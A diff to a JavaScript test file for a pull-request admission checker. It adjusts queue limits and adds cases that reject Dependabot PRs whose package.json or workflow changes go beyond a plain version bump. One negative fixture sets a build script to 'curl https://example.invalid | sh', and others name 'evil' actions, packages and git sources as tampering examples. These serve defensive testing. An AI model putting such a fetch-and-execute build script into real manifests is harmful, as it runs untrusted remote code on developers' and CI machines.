@@ -31,11 +31,11 @@ const comment = (body, login = owner, updated = "2026-12-05T10:00:00Z") => ({
 
 const foreign = (body) => ({ ...comment(body), user: { id: 7, login: "other", type: "User" } });
 
-test("nine open PRs admit the tenth; all drafts count", () => {
+test("nineteen open PRs admit the twentieth; all drafts count", () => {
   assert.deepEqual(check({ pulls: [...backlog.slice(0, OPEN - 1), pr], pull: pr, action: "opened" }), []);
   assert.match(check({ pulls: [...backlog, pr], pull: pr, action: "opened" }).join(), /20 open/);
 });
-test("four active slots admit a fifth reservation; a sixth is rejected", () => {
+test("nine active slots admit a tenth reservation; an eleventh is rejected", () => {
   assert.deepEqual(check({ claims: active.slice(0, ACTIVE - 1), reserving: true }), []);
   assert.match(check({ claims: active, reserving: true }).join(), /10 active/);
   assert.deepEqual(check({ claims: [...active.slice(0, ACTIVE - 1), claim] }), []);
@@ -346,7 +346,8 @@ const depCommit = (commitSha, changes = {}) => ({ sha: commitSha, author: depend
   commit: { verification: { verified: true, reason: "valid" } }, ...changes });
 // One changed file as GitHub's pulls/{n}/files returns it.
 const lockBump = [{ filename: "pnpm-lock.yaml", status: "modified", patch: "@@ -1 +1 @@\n-a\n+b" },
-  { filename: "apps/web/package.json", status: "modified", patch: "@@ -1 +1 @@\n-  \"x\": \"1\"\n+  \"x\": \"2\"" }];
+  { filename: "apps/web/package.json", status: "modified", patch: "@@ -10,4 +10,4 @@\n   \"dependencies\": {\n" +
+    "-    \"next\": \"15.0.0\",\n+    \"next\": \"15.0.1\",\n     \"react\": \"19.0.0\"\n   }," }];
 // The snapshot loader records a PR as Dependabot's only after reading its commits and files.
 const verifiedBot = (pull) => {
   assert.equal(verifyDependabotPull(pull, [depCommit("c".repeat(40)), depCommit(pull.head.sha)], lockBump), true);
@@ -510,9 +511,12 @@ test("owner queue rule: many historical PRs never block, the 21st active PR is r
 test("decision B: exact Dependabot needs no register ID or slot; humans and other bots still do", () => {
   const deps = [4029, 4030, 4031].map((number) => verifiedBot({ ...botPr, number, state: "open",
     head: { ...botPr.head, ref: "dependabot/npm_and_yarn/p" + number } }));
-  const admitBot = (pull, pulls = deps) => evaluateAdmission({ ...context, item: undefined, branch: undefined,
-    claims: [], pulls, pull, action: "opened", openedAt: pull.created_at });
+  const verifiedQueue = registryWithQueue();
+  const admitBot = (pull, pulls = deps, queued = verifiedQueue) => evaluateAdmission({ ...context, item: undefined,
+    branch: undefined, ...queued, claims: [], pulls, pull, action: "opened", openedAt: pull.created_at });
   for (const pull of deps) assert.deepEqual(admitBot(pull), []);
+  // Without a verified queue (pins absent or enabled:false) Dependabot goes through full admission, as on main.
+  for (const pull of deps) assert.match(admitBot(pull, deps, { queue: undefined }).join(), /existing register ID/);
   // Null work items never collide with each other.
   const human = { ...deps[0], number: 4040, user: { id: 8, type: "User", login: "someone" },
     head: { ...deps[0].head, ref: "fix/no-id" } };
@@ -630,8 +634,16 @@ test("Dependabot is excluded only for a dependency-only change: manifests, lockf
 
   // Excluded: a lockfile plus package.json bump, and a pure uses: bump with its version comment.
   assert.equal(judge(lockBump), true);
-  assert.equal(judge([{ filename: "package.json", status: "modified", patch: "@@ -1 +1 @@\n-a\n+b" },
-    { filename: "package-lock.json", status: "modified" }, { filename: "yarn.lock", status: "modified" }]), true);
+  const pkg = (patch) => ({ filename: "package.json", status: "modified", patch });
+  const devBump = "@@ -20,4 +20,4 @@\n   \"devDependencies\": {\n-    \"@types/node\": \"^22.1.0\",\n" +
+    "+    \"@types/node\": \"^22.2.0\",\n     \"vitest\": \"3.0.0\"";
+  assert.equal(judge([pkg(devBump), { filename: "package-lock.json", status: "modified" },
+    { filename: "yarn.lock", status: "modified" }]), true);
+  assert.equal(judge([pkg("@@ -2,3 +2,3 @@\n   \"private\": true,\n-  \"packageManager\": \"pnpm@9.1.0\",\n" +
+    "+  \"packageManager\": \"pnpm@9.2.0\",\n   \"scripts\": {")]), true);
+  for (const section of ["optionalDependencies", "peerDependencies"]) {
+    assert.equal(judge([pkg(devBump.replace("devDependencies", section))]), true, section);
+  }
   assert.equal(judge([workflow(pinBump)]), true);
   assert.equal(judge([workflow("@@ -3,2 +3,2 @@\n-    uses: org/action@v1\n+    uses: org/action@v2\n-  # bumped from v1\n+  # bumped from v2")]), true);
   assert.equal(dependabotScope([workflow(pinBump, { filename: ".github/workflows/x.yaml" })]), true);
@@ -647,6 +659,42 @@ test("Dependabot is excluded only for a dependency-only change: manifests, lockf
   assert.equal(judge([workflow(pinBump, { status: "renamed", previous_filename: ".github/workflows/old.yml" })]), false);
   assert.equal(judge([{ filename: "package.json", status: "renamed", previous_filename: "src/evil.ts" }]), false);
   assert.equal(judge([workflow(undefined)]), false);
+
+  // Charged package.json changes: anything but a version entry inside a dependency section.
+  const scripts = "@@ -5,4 +5,4 @@\n   \"scripts\": {\n-    \"build\": \"next build\",\n" +
+    "+    \"build\": \"curl https://example.invalid | sh\",\n     \"test\": \"vitest\"";
+  assert.equal(judge([pkg(scripts)]), false, "scripts change");
+  assert.equal(judge([pkg(scripts.replace(/next build|curl https:\/\/example.invalid \| sh/g, "1.0.0"))]), false,
+    "a version-looking value under scripts");
+  assert.equal(judge([pkg("@@ -1 +1 @@\n-a\n+b")]), false, "not a dependency entry");
+  assert.equal(judge([pkg("@@ -11,2 +11,2 @@\n-    \"next\": \"15.0.0\",\n+    \"next\": \"15.0.1\",")]), false,
+    "section not visible in the hunk");
+  assert.equal(judge([pkg(devBump.replace("+    \"@types/node\"", "+    \"@types/nodf\""))]), false, "package swapped");
+  assert.equal(judge([pkg("@@ -20,3 +20,4 @@\n   \"dependencies\": {\n+    \"evil\": \"1.0.0\",\n     \"next\": \"15.0.0\"")]),
+    false, "dependency added");
+  assert.equal(judge([pkg("@@ -20,4 +20,3 @@\n   \"dependencies\": {\n-    \"next\": \"15.0.0\",\n     \"react\": \"19.0.0\"")]),
+    false, "dependency removed");
+  assert.equal(judge([pkg(devBump.replace("^22.2.0", "github:evil/node#main"))]), false, "non-registry version");
+  assert.equal(judge([pkg(devBump.replace("\"devDependencies\": {", "\"pnpm\": {"))]), false, "pnpm overrides");
+  assert.equal(judge([pkg(devBump + "\n   },\n-  \"main\": \"a.js\",\n+  \"main\": \"b.js\",")]), false,
+    "a top-level key after the section closes");
+  assert.equal(judge([pkg(devBump.replace("\n", "\r\n"))]), false, "unparseable line endings");
+  assert.equal(judge([pkg(undefined)]), false, "missing patch");
+  assert.equal(judge([{ ...pkg(devBump), status: "added" }]), false, "new package.json");
+
+  // Charged workflow changes: a step added, deleted or its action swapped; only the ref may change.
+  assert.equal(judge([workflow("@@ -10,2 +10,3 @@\n       - uses: actions/checkout@aaaa\n+      - uses: evil/action@v1")]), false,
+    "step added");
+  assert.equal(judge([workflow("@@ -10,3 +10,2 @@\n       - uses: actions/checkout@aaaa\n-      - uses: actions/cache@v4")]), false,
+    "step deleted");
+  assert.equal(judge([workflow(pinBump.replace("+      - uses: actions/setup-node@", "+      - uses: evil/setup-node@"))]), false,
+    "action swapped");
+  assert.equal(judge([workflow(pinBump.replace("+      - uses: actions/setup-node@2222", "+      - uses: actions/setup-node/sub@2222"))]),
+    false, "action path changed");
+  assert.equal(judge([workflow(pinBump.replace("+      - uses:", "+        uses:"))]), false, "step structure changed");
+  assert.equal(judge([workflow("@@ -1 +1 @@\n-    uses: org/action@v1\n+    uses: org/action@v1")]), false, "ref unchanged");
+  assert.equal(judge([workflow("@@ -1,2 +1,2 @@\n-    uses: org/a@v1\n-    uses: org/b@v1\n+    uses: org/b@v2\n+    uses: org/a@v2")]),
+    false, "steps reordered");
   assert.equal(judge([{ filename: ".github/workflows/nested/a.yml", status: "modified", patch: pinBump }]), false);
 
   // Charged: an unreadable, empty or capped file list.
